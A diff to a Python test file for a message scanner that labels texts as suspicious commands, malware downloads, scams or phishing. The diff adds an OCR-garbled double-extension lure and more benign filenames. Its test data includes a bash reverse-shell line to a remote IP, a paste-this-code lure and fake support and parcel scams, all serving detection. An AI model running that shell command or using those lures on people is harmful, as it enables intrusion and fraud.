@@ -38,6 +38,7 @@ def test_extract_urls_skips_code_and_files():
     ("bash -i >& /dev/tcp/198.51.100.7/4444 0>&1", "suspicious_command"),
     ("Press Win + R then press CTRL + V to paste the verification code", "suspicious_command"),
     ("Here are the photos 📎 photo_2026.jpg.exe", "malware_download"),
+    ("hey! here are the photos 📎 IMG_2291,jpg.exe 842 KB", "malware_download"),  # OCR read the first dot as a comma
     ("WARNING! Your computer is infected. Call Microsoft Support: +1-888-555-0101", "scam"),
     ("Send 0.5 BTC and receive 1 BTC back instantly!", "scam"),
     ("[DHL] Your parcel is on hold due to an unpaid customs fee", "phishing"),
@@ -50,7 +51,8 @@ def test_rules_detect(text, category):
 
 def test_benign_text_has_no_strong_evidence():
     benign = ("git status\nOn branch main\nnothing to commit\npip install numpy torch\n"
-              "Meeting moved to 3pm. Notes: https://docs.python.org/3/library/re.html")
+              "Meeting moved to 3pm. Notes: https://docs.python.org/3/library/re.html\n"
+              "Export as pdf,png or txt. Attached: latency_breakdown.png, report.pdf, python-3.12.4-amd64.exe")
     ev = analyze_text(benign)
     assert max(ev.class_scores.values(), default=0) < 0.3
     assert scan_text("") == []
